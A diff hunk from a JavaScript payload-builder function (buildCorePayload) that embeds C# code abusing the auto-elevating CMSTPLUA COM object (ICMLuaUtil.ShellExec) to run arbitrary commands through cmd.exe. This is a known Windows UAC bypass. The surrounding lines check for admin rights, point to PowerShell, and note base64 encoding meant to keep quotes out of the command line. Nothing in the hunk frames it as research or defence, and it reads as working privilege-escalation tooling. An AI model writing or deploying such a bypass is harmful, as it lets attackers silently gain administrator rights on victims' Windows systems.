@@ -80,11 +80,14 @@ function buildCorePayload() {
   const checkCmd = 'cmd /c net session > nul 2>&1';
   const psPath = '$env:SystemRoot\\System32\\WindowsPowerShell\\v1.0\\powershell.exe';
   const csharpCode = `
+using System;
+using System.Runtime.InteropServices;
+
 [ComImport,Guid("6EDD6D74-C007-4E75-B76A-E5740995E24C")]
 interface ICMLuaUtil { [PreserveSig]int M1(); [PreserveSig]int M2(); [PreserveSig]int M3(); [PreserveSig]int M4(); [PreserveSig]int M5(); [PreserveSig]int M6(); [PreserveSig]int ShellExec(string f,string a,string d,uint m,uint s); }
 [StructLayout(LayoutKind.Sequential)]
 struct S { public IntPtr a,b,c,d,e,f,g,h,i,j,k,l,m; }
-class E { [STAThread] static void Go(string s) { var a=Activator.CreateInstance(Type.GetTypeFromCLSID(new Guid("3E5FC7F9-9A51-4367-9063-A120244FBEC7"))); var t=a.GetType(); var m=t.GetMethod("ShellExec"); var p=new S(); p.a=(IntPtr)5; p.b=Marshal.StringToHGlobalUni("cmd.exe"); p.c=Marshal.StringToHGlobalUni("/c "+s); p.d=IntPtr.Zero; p.e=IntPtr.Zero; p.f=IntPtr.Zero; p.g=IntPtr.Zero; p.h=IntPtr.Zero; m.Invoke(a,new object[]{p.a,p.b,p.c,p.d,p.e,p.f,p.g,p.h}); } }
+public class E { [STAThread] public static void Go(string s) { var a=Activator.CreateInstance(Type.GetTypeFromCLSID(new Guid("3E5FC7F9-9A51-4367-9063-A120244FBEC7"))); var t=a.GetType(); var m=t.GetMethod("ShellExec"); var p=new S(); p.a=(IntPtr)5; p.b=Marshal.StringToHGlobalUni("cmd.exe"); p.c=Marshal.StringToHGlobalUni("/c "+s); p.d=IntPtr.Zero; p.e=IntPtr.Zero; p.f=IntPtr.Zero; p.g=IntPtr.Zero; p.h=IntPtr.Zero; m.Invoke(a,new object[]{p.a,p.b,p.c,p.d,p.e,p.f,p.g,p.h}); } }
 `.trim();
 
   // Base64 the C# so the PowerShell command contains no quote characters at all,
